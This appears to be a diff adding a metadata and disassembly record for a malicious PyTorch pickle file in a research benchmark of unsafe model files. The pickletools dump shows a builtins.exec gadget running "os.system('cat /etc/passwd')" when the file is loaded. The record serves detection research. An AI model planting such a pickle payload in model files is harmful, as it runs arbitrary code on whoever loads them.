@@ -1,0 +1,27 @@
+# meta for t0_pb_exec.pt
+benchmark_id:   26
+tier:           T0
+container_format: pt-legacy
+attack_surface: S1
+marker:         (inline; builtins.exec payload)
+gadget_chain:   builtins.exec
+collected_from: /home/yu/pickle_research/models/malicious/Shayo/pickle_test/pickle_test/pickle_test.pt
+collected_at:   2026-06-10T02:58:54.000067-04:00
+size_bytes:     238064
+sha256:         244f78d49a7e70288d6fab895b328ab8e45fb3e4a941e451aeacc3852a9640d0
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T0/t0_pb_exec.pt: data
+
+## pickletools (best-effort)
+    0: \x80 PROTO      3 Protocol version indicator.
+    2: c    GLOBAL     'builtins exec' Push a global object (module.attr) on the stack.
+   17: X    BINUNICODE "os.system('cat /etc/passwd')" Push a Python Unicode string object.
+   50: \x85 TUPLE1                                    Build a one-tuple out of the topmost item on the stack.
+   51: R    REDUCE                                    Push an object built from a callable and an argument tuple.
+   52: \x80 PROTO      2                              Protocol version indicator.
+   54: \x8a LONG1      119547037146038801333356       Long integer using one-byte length.
+   66: .    STOP                                      Stop the unpickling machine.
+highest protocol among opcodes = 2
+
+[pickletools error] ValueError: stack not empty after STOP: [any]
